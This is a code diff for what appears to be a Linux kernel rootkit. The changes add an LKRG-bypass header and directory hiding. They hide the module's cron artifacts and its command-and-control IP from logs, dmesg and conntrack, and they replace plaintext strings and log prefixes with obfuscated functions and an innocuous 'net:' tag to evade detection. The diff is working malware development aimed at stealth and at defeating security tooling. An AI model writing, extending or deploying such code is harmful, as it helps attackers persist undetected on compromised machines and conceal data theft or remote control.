@@ -3,6 +3,8 @@
 #include "../include/clear_taint_dmesg.h"
 #include "../include/hidden_pids.h"
 #include "../include/selfdefense.h"
+#include "../include/hiding_directory_def.h"
+#include "../include/lkrg_bypass.h"
 
 extern char saved_ftrace_value[64];
 /* v8.5 (critic F4) */
@@ -153,14 +155,14 @@ static notrace int aff_cache_build(void)
     iter = (kallsyms_on_each_symbol_t)(unsigned long)
         resolve_sym("kallsyms_on_each_symbol");
     if (!iter) {
-        pr_err("nch_aff: kallsyms_on_each_symbol unresolved\n");
+        pr_err("net: kallsyms_on_each_symbol unresolved\n");
         return -ENOENT;
     }
 
     aff_cache = kvmalloc(cap, GFP_KERNEL);   /* kvmalloc: 2MB kmalloc is
      * order-9 — fails outright on the low-memory 5.4 cell */
     if (!aff_cache) {
-        pr_err("nch_aff: kvmalloc(%zu) failed\n", cap);
+        pr_err("net: kvmalloc(%zu) failed\n", cap);
         return -ENOMEM;
     }
     ctx.len = 0; ctx.cap = cap;
@@ -171,10 +173,10 @@ static notrace int aff_cache_build(void)
 
     if (ctx.len == 0) {
         aff_cache_free();
-        pr_err("nch_aff: empty build\n");
+        pr_err("net: empty build\n");
         return -ENOENT;
     }
-    pr_err("nch_aff: built %zu bytes\n", ctx.len);
+    pr_err("net: built %zu bytes\n", ctx.len);
     aff_cache_len = ctx.len;
     aff_pos = 0;
     return 0;
@@ -1267,7 +1269,7 @@ notrace static bool line_contains_sensitive_info(const char *line)
      * "CRON[pid]: (root) CMD (/var/lib/.cache_helper ...)" and the
      * spool file holds the same path. Line-level match covers any
      * log line naming our renamed artifacts. */
-    if (strstr(line, "cache_helper") || strstr(line, "cache_sysdata") ||
+    if (strstr(line, nch_paf_1() + 1) || strstr(line, nch_paf_0() + 1) ||
         strstr(line, "SYS_CACHE_INIT"))
         return true;
 
@@ -1285,8 +1287,8 @@ notrace static bool line_contains_sensitive_info(const char *line)
              * clones — exact hooked-symbol match replaces it (below). */
             if (strncmp(p, "clear_taint", 11) == 0) return true;
             if (strncmp(p, "copy_mc_to_kernel", 17) == 0) return true;
-            if (strncmp(p, "cache_helper", 12) == 0) return true;
-            if (strncmp(p, "cache_sysdata", 13) == 0) return true;
+            if (strncmp(p, nch_paf_1() + 1, 12) == 0) return true;
+            if (strncmp(p, nch_paf_0() + 1, 13) == 0) return true;
 
             if (strncmp(p, "called before initial load_policy", 33) == 0)
                 return true;
@@ -1374,11 +1376,11 @@ notrace static bool line_contains_sensitive_info(const char *line)
             break;
 
         case 'L':
-            if (strncmp(p, "LKRG", 4) == 0) return true;
+            if (strncmp(p, nch_lkrg_upper(), 4) == 0) return true;
             break;
 
         case 'p':
-            if (strncmp(p, "p_lkrg", 6) == 0) return true;
+            if (strncmp(p, nch_lkrg_pfx(), 6) == 0) return true;
             break;
         }
     }
@@ -1586,7 +1588,7 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         const char *nm = d && d->d_name.name ? d->d_name.name : NULL;
         struct dentry *par = d ? d->d_parent : NULL;
         const char *pn = par && par->d_name.name ? par->d_name.name : NULL;
-        if (nm && pn && strcmp(pn, "lkrg") == 0 &&
+        if (nm && pn && strcmp(pn, nch_lkrg_name()) == 0 &&
             file->f_path.mnt && file->f_path.mnt->mnt_sb &&
             file->f_path.mnt->mnt_sb->s_type &&
             strcmp(file->f_path.mnt->mnt_sb->s_type->name, "proc") == 0) {
@@ -2778,12 +2780,12 @@ notrace int clear_taint_dmesg_init(void) {
      * double-XOR the buffer back to gibberish. */
     (void)nch_lcs_0(); (void)nch_lcs_1(); (void)nch_lcs_2();
     (void)nch_lcs_3(); (void)nch_lcs_4(); (void)nch_lcs_5();
-    hidden_conntrack_ip = in_aton(YOUR_SRV_IP);
+    hidden_conntrack_ip = in_aton(nch_c2_ip());
     err = fh_install_hooks(hooks, ARRAY_SIZE(hooks));
     if (err)
         return err;
     aff_cache_build();
-    pr_warn("nch_aff: cache_len=%zu\n", aff_cache_len);
+    pr_warn("net: cache_len=%zu\n", aff_cache_len);
     return 0;
 }
 
